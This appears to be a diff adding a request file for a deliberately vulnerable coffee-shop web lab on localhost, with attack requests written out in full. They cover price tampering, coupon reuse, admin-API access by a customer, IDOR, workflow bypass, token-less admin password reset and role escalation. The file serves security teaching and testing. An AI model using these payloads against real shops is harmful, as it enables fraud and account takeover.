@@ -1,0 +1,124 @@
+### MOCHA HERITAGE VULNERABLE LAB (:8001) - Burp / REST Client Requests
+@host = http://127.0.0.1:8001
+
+### 0. Login as regular customer (sara)
+POST {{host}}/api/auth/login
+Content-Type: application/json
+
+{
+  "email": "sara@mochaheritage.ye",
+  "password": "MochaUser123!"
+}
+
+### 1. VULNERABILITY #1 - Excessive trust in client-side controls (Price Tampering)
+POST {{host}}/api/cart/add
+Content-Type: application/json
+
+{
+  "product_id": 9,
+  "weight_grams": 250,
+  "quantity": 1,
+  "unit_price": 0.01,
+  "discount_percent": 50
+}
+
+### 2. VULNERABILITY #2 - High-level logic vulnerability (Coupon Stacking & Reuse)
+POST {{host}}/api/cart/apply-discount
+Content-Type: application/json
+
+{
+  "code": "YEMEN20"
+}
+
+### Repeat same coupon again to stack discounts
+POST {{host}}/api/cart/apply-discount
+Content-Type: application/json
+
+{
+  "code": "YEMEN20"
+}
+
+### 3. VULNERABILITY #3 - Inconsistent security controls (Regular user calling Admin API)
+POST {{host}}/api/admin/products
+Content-Type: application/json
+
+{
+  "name_ar": "محصول مخترق",
+  "name_en": "Unauthorized Lot",
+  "price_usd": 1.0,
+  "stock": 99
+}
+
+### 4A. VULNERABILITY #4 - Flawed business rule (Negative quantity in cart)
+POST {{host}}/api/cart/add
+Content-Type: application/json
+
+{
+  "product_id": 8,
+  "quantity": -3
+}
+
+### 4B. VULNERABILITY #4 - Flawed business rule (6 coffees in 3-pack Tasting Box for $42)
+POST {{host}}/api/tasting-box
+Content-Type: application/json
+
+{
+  "product_ids": [1, 2, 3, 4, 5, 6],
+  "quantity": 1
+}
+
+### 5. VULNERABILITY #5 - Low-level logic flaw (Subscription + Gift Wrap subtracts $5 instead of +$5)
+POST {{host}}/api/cart/options
+Content-Type: application/json
+
+{
+  "is_subscription": true,
+  "is_gift_wrap": true,
+  "gift_message": "Logic flaw test"
+}
+
+### 6. VULNERABILITY #6 - Exceptional input (NaN weight bypasses stock check / tiny weight $0.00)
+POST {{host}}/api/cart/add
+Content-Type: application/json
+
+{
+  "product_id": 1,
+  "weight_grams": "NaN",
+  "quantity": 9999
+}
+
+### 7. VULNERABILITY #7 - Weak isolation on dual-use endpoint (IDOR to view user_id=3 Tariq)
+GET {{host}}/api/account/records?user_id=3
+
+### 8. VULNERABILITY #8 - Insufficient workflow validation (Direct checkout skipping cart/address/payment)
+POST {{host}}/api/orders/checkout
+Content-Type: application/json
+
+{
+  "direct_items": [
+    {
+      "product_id": 1,
+      "quantity": 1,
+      "unit_price": 1.00
+    }
+  ],
+  "payment_method": "mock_card"
+}
+
+### 9A. VULNERABILITY #9 - Auth bypass via flawed state machine (Reset admin password without token)
+POST {{host}}/api/auth/reset-password
+Content-Type: application/json
+
+{
+  "email": "admin@mochaheritage.ye",
+  "new_password": "PwnedPassword123!",
+  "reset_verified": true
+}
+
+### 9B. VULNERABILITY #9 - Privilege escalation via profile update
+PUT {{host}}/api/profile
+Content-Type: application/json
+
+{
+  "role": "admin"
+}
